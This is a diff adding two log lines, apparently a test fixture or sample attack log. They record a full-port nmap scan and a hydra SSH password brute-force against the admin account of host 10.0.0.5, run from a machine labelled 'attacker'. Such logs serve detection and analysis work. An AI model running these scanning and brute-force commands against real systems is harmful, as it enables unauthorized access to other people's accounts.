@@ -1,0 +1,2 @@
+2024-03-05T10:00:03Z attacker zsh[44]: nmap -sV -p- 10.0.0.5
+2024-03-05T10:02:10Z attacker zsh[44]: hydra -l admin -P rockyou.txt ssh://10.0.0.5
